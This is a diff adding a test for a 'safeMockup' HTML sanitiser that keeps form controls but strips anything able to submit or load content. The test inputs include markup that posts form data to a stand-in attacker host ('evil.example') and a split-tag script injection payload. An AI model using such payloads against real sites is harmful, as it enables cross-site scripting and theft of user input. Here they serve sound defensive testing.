@@ -23,6 +23,12 @@ describe('safeMockup', () => {
     expect(out).toMatch(/<\w/);
   });
 
+  it('keeps the form controls a mockup needs (inputs, buttons, selects, textareas) but nothing that could submit or load', () => {
+    const out = safeMockup('<form action="https://evil.example/x" method="post"><label>Name</label><input class="input" value="Khaled" formaction="https://evil.example/y"><select class="select"><option>One</option></select><textarea class="textarea">note</textarea><button class="btn" formaction="https://evil.example/z" autofocus>Save</button><input type="image" src="https://evil.example/i.png"></form>')!;
+    for (const kept of ['<input class="input"', '<select class="select"', '<textarea class="textarea"', '<button class="btn"', 'Khaled']) expect(out).toContain(kept);
+    for (const gone of ['<form', 'action', 'evil.example', 'autofocus']) expect(out).not.toContain(gone);
+  });
+
   it('cannot be rebuilt from the pieces around a removed tag', () => {
     const out = safeMockup('<scr<script></script>ipt>alert(1)</scr<script></script>ipt><p>hi there</p>')!;
     expect(out.toLowerCase()).not.toContain('<script');
